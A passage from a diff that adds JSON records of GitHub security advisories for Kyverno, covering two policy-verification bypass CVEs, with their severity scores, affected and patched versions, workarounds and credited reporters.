[fixed](https://github.com/kyverno/kyverno/pull/12237) by [Mohcode](https://github.com/Mohdcode). But i think it should be registered as security problem such as it allows to bypass part of the verification mechanism and Kyverno users should be aware of it.",
+        "severity":  "medium",
+        "author":  null,
+        "publisher":  {
+                          "login":  "JimBugwadia",
+                          "id":  5489990,
+                          "node_id":  "MDQ6VXNlcjU0ODk5OTA=",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/5489990?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/JimBugwadia",
+                          "html_url":  "https://github.com/JimBugwadia",
+                          "followers_url":  "https://api.github.com/users/JimBugwadia/followers",
+                          "following_url":  "https://api.github.com/users/JimBugwadia/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/JimBugwadia/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/JimBugwadia/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/JimBugwadia/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/JimBugwadia/orgs",
+                          "repos_url":  "https://api.github.com/users/JimBugwadia/repos",
+                          "events_url":  "https://api.github.com/users/JimBugwadia/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/JimBugwadia/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-46mp-8w32-6g94",
+                                "type":  "GHSA"
+                            },
+                            {
+                                "value":  "CVE-2025-29778",
+                                "type":  "CVE"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2025-03-24T05:24:44Z",
+        "published_at":  "2025-03-24T05:24:44Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "",
+                                                    "name":  ""
+                                                },
+                                    "vulnerable_version_range":  "v1.13.0 - v1.13.5",
+                                    "patched_versions":  "v1.13.6, v1.14.0",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:C/C:N/I:H/A:N",
+                                                "score":  5.8
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-285",
+                         "name":  "Improper Authorization"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-285"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "frgt10cs",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "frgt10cs",
+                                                  "id":  37965385,
+                                                  "node_id":  "MDQ6VXNlcjM3OTY1Mzg1",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/37965385?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/frgt10cs",
+                                                  "html_url":  "https://github.com/frgt10cs",
+                                                  "followers_url":  "https://api.github.com/users/frgt10cs/followers",
+                                                  "following_url":  "https://api.github.com/users/frgt10cs/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/frgt10cs/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/frgt10cs/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/frgt10cs/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/frgt10cs/orgs",
+                                                  "repos_url":  "https://api.github.com/users/frgt10cs/repos",
+                                                  "events_url":  "https://api.github.com/users/frgt10cs/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/frgt10cs/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  2,
+        "cvss":  {
+                     "vector_string":  "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:C/C:N/I:H/A:N",
+                     "score":  5.8
+                 }
+    },
+    {
+        "ghsa_id":  "GHSA-m3cq-xcx9-3gvm",
+        "cve_id":  "CVE-2022-47633",
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-m3cq-xcx9-3gvm",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-m3cq-xcx9-3gvm",
+        "summary":  "Bypass of verifyImages rule possible with malicious proxy/registry",
+        "description":  "### Impact\r\n\r\nUsers of Kyverno on versions 1.8.3 or 1.8.4 who use `verifyImages` rules to verify container image signatures, and do not prevent use of unknown registries.\r\n\r\n### Patches\r\n\r\nThis issue has been fixed in version [1.8.5](https://github.com/kyverno/kyverno/releases/tag/v1.8.5)\r\n\r\n### Workarounds\r\n\r\nConfigure a Kyverno policy to restrict registries to a set of secure trusted image registries ([sample](https://kyverno.io/policies/best-practices/restrict_image_registries/restrict_image_registries/)).\r\n\r\n### References\r\n\r\n\r\n",
+        "severity":  "high",
+        "author":  null,
+        "publisher":  {
+                          "login":  "chipzoller",
+                          "id":  29008123,
+                          "node_id":  "MDQ6VXNlcjI5MDA4MTIz",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/29008123?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/chipzoller",
+                          "html_url":  "https://github.com/chipzoller",
+                          "followers_url":  "https://api.github.com/users/chipzoller/followers",
+                          "following_url":  "https://api.github.com/users/chipzoller/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/chipzoller/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/chipzoller/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/chipzoller/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/chipzoller/orgs",
+                          "repos_url":  "https://api.github.com/users/chipzoller/repos",
+                          "events_url":  "https://api.github.com/users/chipzoller/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/chipzoller/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-m3cq-xcx9-3gvm",
+                                "type":  "GHSA"
+                            },
+                            {
+                                "value":  "CVE-2022-47633",
+                                "type":  "CVE"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2022-12-22T15:42:30Z",
+        "published_at":  "2022-12-21T17:05:31Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "kyverno",
+                                                    "name":  "Kyverno"
+                                                },
+                                    "vulnerable_version_range":  "1.8.3-1.8.4",
+                                    "patched_versions":  "1.8.5",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+
+                 ],
+        "cwe_ids":  [
+
+                    ],
+        "credits":  [
+                        {
+                            "login":  "slashben",
+                            "type":  "analyst"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "slashben",
+                                                  "id":  59160382,
+                                                  "node_id":  "MDQ6VXNlcjU5MTYwMzgy",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/59160382?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/slashben",
+                                                  "html_url":  "https://github.com/slashben",
+                                                  "followers_url":  "https://api.github.com/users/slashben/followers",
+                                                  "following_url":  "https://api.github.com/users/slashben/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/slashben/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/slashben/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/slashben/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/slashben/orgs",
+                                                  "repos_url":  "https://api.github.com/users/slashben/repos",
+                                                  "events_url":  "https://api.github.com/users/slashben/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/slashben/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "analyst",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  0,
+        "cvss":  {
+                     "vector_string":  null,
+                     "score":  null
+                 }
+    }
+]
